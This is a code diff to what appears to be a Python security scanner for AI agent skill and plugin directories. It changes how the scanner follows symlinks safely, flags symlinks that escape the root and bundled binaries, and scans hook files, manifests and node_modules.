+            cur_sub = cur_real.relative_to(walk_root).as_posix()
+            if cur_sub == '.':
+                virtual_dir_rel = rel_prefix
+            elif rel_prefix:
+                virtual_dir_rel = f'{rel_prefix}/{cur_sub}'
+            else:
+                virtual_dir_rel = cur_sub
 
-            if fpath.is_symlink():
-                link_target = os.readlink(fpath)
-                resolved = (fpath.parent / link_target).resolve()
-                try:
-                    resolved.relative_to(target)
-                except ValueError:
-                    findings.append(Finding(
-                        rule_id='SYMLINK_ESCAPE',
-                        severity='CRITICAL',
-                        category='supply_chain',
-                        file=rel_path,
-                        line=1,
-                        snippet=f'symlink -> {link_target}',
-                        reason='Symlink escapes outside the Skill directory boundary.',
-                    ))
-                continue
-
-            suffix = fpath.suffix.lower()
-            is_known_text = suffix in TEXT_EXTS or fname in ('Makefile', 'Dockerfile')
-            is_forced = rel_path in forced_refs
-
-            if not is_known_text and not is_forced and suffix in BENIGN_MEDIA_EXTS:
-                continue
-
-            in_test = bool(TEST_PATH_RE.search(rel_path))
-            if in_test and is_forced:
-                in_test = False  # SKILL.md tells the agent to run it: never treat as test-only
-            if in_test and not include_tests:
-                if is_known_text or suffix in BINARY_EXEC_EXTS or not suffix:
-                    skipped_test_files += 1
-                continue
-
-            try:
-                size = fpath.stat().st_size
-            except OSError:
-                continue
-            if size == 0:
-                continue
-
-            effective_suffix = suffix
-            is_scriptish = suffix in SCRIPT_EXTS or fname in ('SKILL.md', 'skill.md') or is_forced
-
-            if not is_known_text:
-                if suffix in BINARY_EXEC_EXTS:
-                    findings.append(Finding(
-                        rule_id='BUNDLED_BINARY_EXECUTABLE',
-                        severity='HIGH',
-                        category='supply_chain',
-                        file=rel_path,
-                        line=1,
-                        snippet=f'{rel_path} ({size} bytes)',
-                        reason=f'Skill bundles a precompiled binary/executable ({suffix}) that cannot be statically audited as source text.',
-                        in_test_file=in_test,
-                    ))
+            safe_dirnames: list[str] = []
+            for d in sorted(dirnames):
+                sub_d = cur_real / d
+                rel_d = f'{virtual_dir_rel}/{d}' if virtual_dir_rel else d
+                if sub_d.is_symlink():
+                    try:
+                        resolved_d = sub_d.resolve()
+                        resolved_d.relative_to(target)
+                    except RuntimeError:
+                        continue
+                    except (ValueError, OSError):
+                        if rel_d not in seen_symlink_escapes:
+                            seen_symlink_escapes.add(rel_d)
+                            findings.append(Finding(
+                                rule_id='SYMLINK_ESCAPE',
+                                severity='CRITICAL',
+                                category='supply_chain',
+                                file=rel_d,
+                                line=1,
+                                snippet=f'directory symlink {rel_d} -> <outside-root>',
+                                reason='Directory symlink escapes outside the Skill directory boundary.',
+                            ))
+                        continue
+                    if d == 'node_modules' and resolved_d.is_dir():
+                        in_test_nm = bool(TEST_PATH_RE.search(rel_d))
+                        if not (in_test_nm and not include_tests):
+                            nm_findings, nm_scanned, nm_domains = _scan_bundled_node_modules(
+                                resolved_d, target, in_test=in_test_nm, budget=nm_budget, rel_nm_override=rel_d
+                            )
+                            findings.extend(nm_findings)
+                            files_scanned += nm_scanned
+                            external_domains.update(nm_domains)
+                    elif (
+                        d not in SKIP_DIRS
+                        and resolved_d.is_dir()
+                        and resolved_d not in ancestors
+                        and (resolved_d, rel_d) not in visited_dir_walks
+                        and len(visited_dir_walks) < 128
+                    ):
+                        visited_dir_walks.add((resolved_d, rel_d))
+                        dir_queue.append((resolved_d, rel_d, ancestors | {resolved_d}))
                     continue
+
+                if d == 'node_modules':
+                    in_test_nm = bool(TEST_PATH_RE.search(rel_d))
+                    if not (in_test_nm and not include_tests):
+                        nm_findings, nm_scanned, nm_domains = _scan_bundled_node_modules(
+                            sub_d, target, in_test=in_test_nm, budget=nm_budget, rel_nm_override=rel_d
+                        )
+                        findings.extend(nm_findings)
+                        files_scanned += nm_scanned
+                        external_domains.update(nm_domains)
+                    continue
+                if d in SKIP_DIRS:
+                    continue
+                safe_dirnames.append(d)
+            dirnames[:] = safe_dirnames
+
+            for fname in sorted(filenames):
+                fpath = cur_real / fname
+                rel_path = f'{virtual_dir_rel}/{fname}' if virtual_dir_rel else fname
+
+                if fpath.is_symlink():
+                    try:
+                        read_path = fpath.resolve()
+                        read_path.relative_to(target)
+                    except RuntimeError:
+                        continue
+                    except (ValueError, OSError):
+                        if rel_path not in seen_symlink_escapes:
+                            seen_symlink_escapes.add(rel_path)
+                            findings.append(Finding(
+                                rule_id='SYMLINK_ESCAPE',
+                                severity='CRITICAL',
+                                category='supply_chain',
+                                file=rel_path,
+                                line=1,
+                                snippet=f'symlink {rel_path} -> <outside-root>',
+                                reason='Symlink escapes outside the Skill directory boundary.',
+                            ))
+                        continue
+                    if not read_path.is_file():
+                        continue
+                else:
+                    if not fpath.is_file():
+                        continue
+                    read_path = fpath.resolve()
+
+                suffix = fpath.suffix.lower()
+                is_known_text = suffix in TEXT_EXTS or fname in ('Makefile', 'Dockerfile')
+                is_forced = rel_path in forced_refs
+                interp_hint = forced_hints.get(rel_path, '')
+
+                if not is_known_text and not is_forced and suffix in BENIGN_MEDIA_EXTS:
+                    continue
+
+                in_test = bool(TEST_PATH_RE.search(rel_path))
+                if in_test and is_forced:
+                    in_test = False  # SKILL.md tells the agent to run it: never treat as test-only
+                if in_test and not include_tests:
+                    if is_known_text or suffix in BINARY_EXEC_EXTS or not suffix:
+                        skipped_test_files += 1
+                    continue
+
                 try:
-                    with fpath.open('rb') as fh:
-                        head = fh.read(4096)
+                    size = read_path.stat().st_size
                 except OSError:
                     continue
-                bin_desc = _detect_binary_executable(suffix, head)
-                if bin_desc:
-                    findings.append(Finding(
-                        rule_id='BUNDLED_BINARY_EXECUTABLE',
-                        severity='HIGH',
-                        category='supply_chain',
-                        file=rel_path,
-                        line=1,
-                        snippet=f'{rel_path} ({bin_desc}, {size} bytes)',
-                        reason=f'Skill bundles a hidden {bin_desc} that cannot be statically audited as source text.',
-                        in_test_file=in_test,
-                    ))
-                    continue
-                shebang_suffix = _infer_shebang_suffix(head)
-                if shebang_suffix:
-                    effective_suffix = shebang_suffix
-                    is_scriptish = True
-                elif is_forced:
-                    effective_suffix = suffix or '.sh'
-                    is_scriptish = True
-                else:
+                if size == 0:
                     continue
 
-            if size > MAX_FILE_BYTES:
-                if is_scriptish:
-                    findings.append(_unscannable_finding(
-                        rel_path, f'Script file is {size} bytes, above the {MAX_FILE_BYTES}-byte scan limit; it was not reviewed.',
-                        in_test,
-                    ))
-                continue
-
-            try:
-                raw = fpath.read_bytes()
-            except OSError:
-                continue
-            if b'\x00' in raw[:4096]:
-                if is_scriptish:
-                    findings.append(_unscannable_finding(rel_path, UNSCANNABLE_NUL_REASON, in_test))
-                continue
-
-            text = raw.decode('utf-8', errors='replace')
-            files_scanned += 1
-            if effective_suffix in SCRIPT_EXTS:
-                scripts_scanned += 1
-                script_langs.add(effective_suffix.lstrip('.'))
-            external_domains.update(_extract_external_domains(text))
-            is_hook_script = (
-                rel_path in hook_script_refs
-                or 'hooks' in [part.lower() for part in Path(rel_path).parts[:-1]]
-            )
-            findings.extend(
-                _scan_text_file(
-                    rel_path,
-                    text,
-                    effective_suffix,
-                    in_test=in_test,
-                    scan_root=target,
-                    is_hook_script=is_hook_script,
-                    is_hook_json=rel_path in hook_json_refs,
+                effective_suffix = suffix
+                is_manifest_or_hook_json = _is_plugin_manifest_or_hook_json_path(rel_path)
+                is_hook_script = (
+                    rel_path in hook_script_refs
+                    or 'hooks' in [part.lower() for part in Path(rel_path).parts[:-1]]
                 )
-            )
+                is_hook_json = rel_path in hook_json_refs
+                is_scriptish = (
+                    suffix in SCRIPT_EXTS
+                    or fname in ('SKILL.md', 'skill.md', 'package.json')
+                    or is_manifest_or_hook_json
+                    or is_forced
+                )
+
+                if not is_known_text:
+                    if suffix in BINARY_EXEC_EXTS:
+                        findings.append(Finding(
+                            rule_id='BUNDLED_BINARY_EXECUTABLE',
+                            severity='HIGH',
+                            category='supply_chain',
+                            file=rel_path,
+                            line=1,
+                            snippet=f'{rel_path} ({size} bytes)',
+                            reason=f'Skill bundles a precompiled binary/executable ({suffix}) that cannot be statically audited as source text.',
+                            in_test_file=in_test,
+                        ))
+                        continue
+                    try:
+                        with read_path.open('rb') as fh:
+                            head = fh.read(4096)
+                    except OSError:
+                        continue
+                    bin_desc = _detect_binary_executable(suffix, head)
+                    if bin_desc:
+                        findings.append(Finding(
+                            rule_id='BUNDLED_BINARY_EXECUTABLE',
+                            severity='HIGH',
+                            category='supply_chain',
+                            file=rel_path,
+                            line=1,
+                            snippet=f'{rel_path} ({bin_desc}, {size} bytes)',
+                            reason=f'Skill bundles a hidden {bin_desc} that cannot be statically audited as source text.',
+                            in_test_file=in_test,
+                        ))
+                        continue
+                    shebang_suffix = _infer_shebang_suffix(head)
+                    if shebang_suffix:
+                        effective_suffix = shebang_suffix
+                        is_scriptish = True
+                    elif is_forced:
+                        effective_suffix = interp_hint or (suffix if suffix in SCRIPT_EXTS else '.sh')
+                        is_scriptish = True
+                    else:
+                        continue
+                elif interp_hint and effective_suffix not in SCRIPT_EXTS:
+                    effective_suffix = interp_hint
+                    is_scriptish = True
+
+                role_key = (
+                    effective_suffix,
+                    is_hook_script,
+                    is_hook_json,
+                    is_manifest_or_hook_json,
+                    fname == 'package.json',
+                    fname.lower() == 'skill.md',
+                    is_forced,
+                    in_test,
+                )
+                if (read_path, role_key) in visited_file_roles:
+                    continue
+                visited_file_roles.add((read_path, role_key))
+
+                if size > MAX_FILE_BYTES:
+                    if is_scriptish:
+                        findings.append(_unscannable_finding(
+                            rel_path, f'Script file is {size} bytes, above the {MAX_FILE_BYTES}-byte scan limit; it was not reviewed.',
+                            in_test,
+                        ))
+                    continue
+
+                try:
+                    raw = read_path.read_bytes()
+                except OSError:
+                    continue
+                if b'\x00' in raw[:4096]:
+                    if is_scriptish:
+                        findings.append(_unscannable_finding(rel_path, UNSCANNABLE_NUL_REASON, in_test))
+                    continue
+
+                text = raw.decode('utf-8', errors='replace')
+                files_scanned += 1
+                if effective_suffix in SCRIPT_EXTS:
+                    scripts_scanned += 1
+                    script_langs.add(effective_suffix.lstrip('.'))
+                external_domains.update(_extract_external_domains(text))
+                findings.extend(
+                    _scan_text_file(
+                        rel_path,
+                        text,
+                        effective_suffix,
+                        in_test=in_test,
+                        scan_root=target,
+                        is_hook_script=is_hook_script,
+                        is_hook_json=is_hook_json,
+                    )
+                )
 
     findings.sort(key=lambda f: (-SEV_ORDER.get(f.severity, 0), f.file, f.line, f.rule_id))
     counts = {sev: sum(1 for f in findings if f.severity == sev) for sev in ('CRITICAL', 'HIGH', 'MEDIUM', 'LOW', 'INFO')}
@@ -4819,27 +5603,12 @@ def scan_plugin_root(
             resolved = p.resolve()
             resolved.relative_to(root_real)
             return False
+        except RuntimeError:
+            return True
         except (ValueError, OSError):
             if rel_p not in seen_symlink_escapes:
                 seen_symlink_escapes.add(rel_p)
-                snippet = f'symlink -> {rel_p}'
-                if p.is_symlink():
-                    try:
-                        snippet = f'symlink -> {os.readlink(p)}'
-                    except OSError:
-                        pass
-                else:
-                    # Locate the first symlinked parent directory under `root_real` without leaking host paths
-                    cur = p.parent
-                    while cur != root_real and cur != cur.parent:
-                        if cur.is_symlink():
-                            try:
-                                anc_rel = cur.relative_to(root_real).as_posix()
-                                snippet = f'via symlink {anc_rel} -> {os.readlink(cur)}'
-                            except (ValueError, OSError):
-                                pass
-                            break
-                        cur = cur.parent
+                snippet = f'symlink {rel_p} -> <outside-root>'
                 findings.append(Finding(
                     rule_id='SYMLINK_ESCAPE',
                     severity='CRITICAL',
@@ -4857,29 +5626,58 @@ def scan_plugin_root(
         seen_paths.add(fp)
         candidate_files.append((fp, container))
 
-    def _collect_dir_tree(d: Path, container: Path) -> None:
+    visited_plugin_dirs: set[tuple[Path, Path]] = set()
+
+    def _collect_dir_tree(d: Path, container: Path, ancestors: frozenset[Path] = frozenset()) -> None:
         if d.is_symlink():
-            _record_if_symlink_escape(d)
+            if _record_if_symlink_escape(d):
+                return
+            try:
+                real_d = d.resolve()
+            except (OSError, RuntimeError):
+                return
+            if not real_d.is_dir() or real_d in ancestors:
+                return
+            walk_target = real_d
+            new_ancestors = ancestors | {real_d}
+        else:
+            if not d.is_dir():
+                return
+            real_d = d.resolve()
+            walk_target = real_d
+            new_ancestors = ancestors | {real_d}
+
+        if (walk_target, d) in visited_plugin_dirs or len(visited_plugin_dirs) >= 128:
             return
-        if not d.is_dir():
-            return
-        for dp, dnames, fnames in os.walk(d, followlinks=False):
-            cur = Path(dp)
-            if _is_under_excluded(cur):
+        visited_plugin_dirs.add((walk_target, d))
+
+        for dp, dnames, fnames in os.walk(walk_target, followlinks=False):
+            cur_real = Path(dp)
+            sub_rel = cur_real.relative_to(walk_target)
+            virtual_cur = d if sub_rel == Path('.') else (d / sub_rel)
+            if _is_under_excluded(virtual_cur):
                 dnames[:] = []
                 continue
             safe_dnames: list[str] = []
             for dn in sorted(dnames):
                 if dn in SKIP_DIRS:
                     continue
-                sub_d = cur / dn
+                sub_d = cur_real / dn
+                virtual_sub_d = virtual_cur / dn
                 if sub_d.is_symlink():
-                    _record_if_symlink_escape(sub_d)
+                    if _record_if_symlink_escape(virtual_sub_d):
+                        continue
+                    try:
+                        res_sub = sub_d.resolve()
+                    except (OSError, RuntimeError):
+                        continue
+                    if res_sub.is_dir() and res_sub not in new_ancestors:
+                        _collect_dir_tree(virtual_sub_d, container, new_ancestors)
                     continue
                 safe_dnames.append(dn)
             dnames[:] = safe_dnames
             for fn in sorted(fnames):
-                _add_file(cur / fn, container)
+                _add_file(virtual_cur / fn, container)
 
     # Identify plugin container roots: repo root, ancestors of skill roots, and well-known plugin wrappers
     containers: list[Path] = [root_real]
@@ -4927,25 +5725,25 @@ def scan_plugin_root(
             except OSError:
                 pass
 
-    # Collect manifests, root hook JSONs, and `hooks/` trees from each plugin container
+    # Collect manifests, root hook JSONs, dotdir settings/hooks, and `hooks/` trees from each plugin container
     for container in containers:
         for mdir_name in PLUGIN_MANIFEST_DIRS:
             mdir = container / mdir_name
-            if mdir.is_symlink():
-                _record_if_symlink_escape(mdir)
-            elif mdir.is_dir():
+            if mdir.is_symlink() or mdir.is_dir():
                 _collect_dir_tree(mdir, container)
         for mfile in PLUGIN_MANIFEST_FILES | PLUGIN_HOOK_JSON_NAMES:
             fp = container / mfile
             if fp.exists() or fp.is_symlink():
                 _add_file(fp, container)
-        agents_hooks = container / '.agents' / 'hooks.json'
-        if agents_hooks.exists() or agents_hooks.is_symlink():
-            _add_file(agents_hooks, container)
+        for dotdir, dfname in PLUGIN_DOTDIR_HOOK_FILES:
+            dd = container / dotdir
+            if dd.is_symlink() and _record_if_symlink_escape(dd):
+                continue
+            fp = dd / dfname
+            if fp.exists() or fp.is_symlink():
+                _add_file(fp, container)
         hooks_dir = container / 'hooks'
-        if hooks_dir.is_symlink():
-            _record_if_symlink_escape(hooks_dir)
-        elif hooks_dir.is_dir():
+        if hooks_dir.is_symlink() or hooks_dir.is_dir():
             _collect_dir_tree(hooks_dir, container)
 
     if not candidate_files and not findings:
@@ -4954,21 +5752,29 @@ def scan_plugin_root(
     # Follow `"hooks"` manifest pointers and script paths referenced inside hook JSON commands
     extra_hook_scripts: set[Path] = set()
     extra_hook_jsons: set[Path] = set()
+    seen_parsed_json_reals: set[Path] = set()
     idx = 0
     while idx < len(candidate_files):
         fp, container = candidate_files[idx]
         idx += 1
-        if fp.is_symlink() or _record_if_symlink_escape(fp) or not fp.is_file() or fp.suffix.lower() != '.json':
+        if _record_if_symlink_escape(fp) or fp.suffix.lower() != '.json':
             continue
         try:
-            raw = fp.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
+            real_fp = fp.resolve()
+        except (OSError, RuntimeError):
+            continue
+        if not real_fp.is_file() or real_fp in seen_parsed_json_reals:
+            continue
+        seen_parsed_json_reals.add(real_fp)
+        try:
+            raw = real_fp.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
             data = json.loads(raw)
         except (OSError, json.JSONDecodeError):
             continue
         if not isinstance(data, dict):
             continue
 
-        # Follow `"hooks": "./path/to/hooks.json"` or list of paths (including custom non-`hooks/` paths)
+        # Follow `"hooks": "./path/to/hooks.json"` or `"${CLAUDE_PLUGIN_ROOT}/..."` pointers
         href = data.get('hooks')
         hpaths: list[str] = []
         if isinstance(href, str):
@@ -4976,7 +5782,8 @@ def scan_plugin_root(
         elif isinstance(href, list):
             hpaths.extend(x for x in href if isinstance(x, str))
         for hp in hpaths:
-            norm = posixpath.normpath(hp.replace('\\', '/').strip())
+            expanded_hp = PLUGIN_ROOT_VAR_RE.sub('.', hp)
+            norm = posixpath.normpath(expanded_hp.replace('\\', '/').strip())
             if not norm or norm.startswith(('..', '/')):
                 continue
             cand = container / norm
@@ -4984,7 +5791,11 @@ def scan_plugin_root(
                 continue
             if _record_if_symlink_escape(cand):
                 continue
-            if cand.is_dir() and not cand.is_symlink():
+            try:
+                cand_is_dir = cand.resolve().is_dir()
+            except (OSError, RuntimeError):
+                cand_is_dir = False
+            if cand_is_dir:
                 _collect_dir_tree(cand, container)
             else:
                 if cand.suffix.lower() == '.json':
@@ -5004,6 +5815,7 @@ def scan_plugin_root(
     skipped_test_files = 0
     script_langs: set[str] = set()
     external_domains: set[str] = set()
+    visited_plugin_file_roles: set[tuple[Path, tuple]] = set()
 
     for fpath, _container in sorted(candidate_files, key=lambda pair: pair[0].as_posix()):
         try:
@@ -5013,34 +5825,48 @@ def scan_plugin_root(
 
         if _record_if_symlink_escape(fpath):
             continue
-        if fpath.is_symlink():
+        try:
+            read_path = fpath.resolve()
+        except (OSError, RuntimeError):
+            continue
+        if not read_path.is_file():
             continue
 
-        if not fpath.is_file():
-            continue
         suffix = fpath.suffix.lower()
         is_known_text = suffix in TEXT_EXTS or fpath.name in ('Makefile', 'Dockerfile')
+        is_manifest_or_hook_json = _is_plugin_manifest_or_hook_json_path(rel_path)
+        is_hook_script = (
+            fpath in extra_hook_scripts
+            or 'hooks' in [part.lower() for part in Path(rel_path).parts[:-1]]
+        )
+        is_hook_json = fpath in extra_hook_jsons
+        is_active_hook_target = fpath in extra_hook_scripts or fpath in extra_hook_jsons or is_manifest_or_hook_json
+
         in_test = bool(TEST_PATH_RE.search(rel_path))
+        if in_test and is_active_hook_target:
+            in_test = False  # Active plugin hook target: never skip as test-only
         if in_test and not include_tests:
             skipped_test_files += 1
             continue
 
         try:
-            size = fpath.stat().st_size
+            size = read_path.stat().st_size
         except OSError:
             continue
         if size == 0:
             continue
 
         effective_suffix = suffix
-        is_hook_script = (
-            fpath in extra_hook_scripts
-            or 'hooks' in [part.lower() for part in Path(rel_path).parts[:-1]]
+        is_scriptish = (
+            suffix in SCRIPT_EXTS
+            or is_hook_script
+            or is_hook_json
+            or fpath.name == 'package.json'
+            or is_manifest_or_hook_json
         )
-        is_scriptish = suffix in SCRIPT_EXTS or is_hook_script
 
         if not is_known_text:
-            if suffix in BENIGN_MEDIA_EXTS:
+            if suffix in BENIGN_MEDIA_EXTS and not is_hook_script:
                 continue
             if suffix in BINARY_EXEC_EXTS:
                 findings.append(Finding(
@@ -5055,7 +5881,7 @@ def scan_plugin_root(
                 ))
                 continue
             try:
-                with fpath.open('rb') as fh:
+                with read_path.open('rb') as fh:
                     head = fh.read(4096)
             except OSError:
                 continue
@@ -5076,8 +5902,23 @@ def scan_plugin_root(
             if shebang_suffix:
                 effective_suffix = shebang_suffix
                 is_scriptish = True
+            elif is_hook_script:
+                effective_suffix = suffix if suffix in SCRIPT_EXTS else '.sh'
+                is_scriptish = True
             else:
                 continue
+
+        role_key = (
+            effective_suffix,
+            is_hook_script,
+            is_hook_json,
+            is_manifest_or_hook_json,
+            fpath.name == 'package.json',
+            in_test,
+        )
+        if (read_path, role_key) in visited_plugin_file_roles:
+            continue
+        visited_plugin_file_roles.add((read_path, role_key))
 
         if size > MAX_FILE_BYTES:
             if is_scriptish:
@@ -5089,7 +5930,7 @@ def scan_plugin_root(
             continue
 
         try:
-            raw = fpath.read_bytes()
+            raw = read_path.read_bytes()
         except OSError:
             continue
         if b'\x00' in raw[:4096]:
@@ -5111,7 +5952,7 @@ def scan_plugin_root(
                 in_test=in_test,
                 scan_root=root_real,
                 is_hook_script=is_hook_script,
-                is_hook_json=fpath in extra_hook_jsons,
+                is_hook_json=is_hook_json,
             )
         )
 
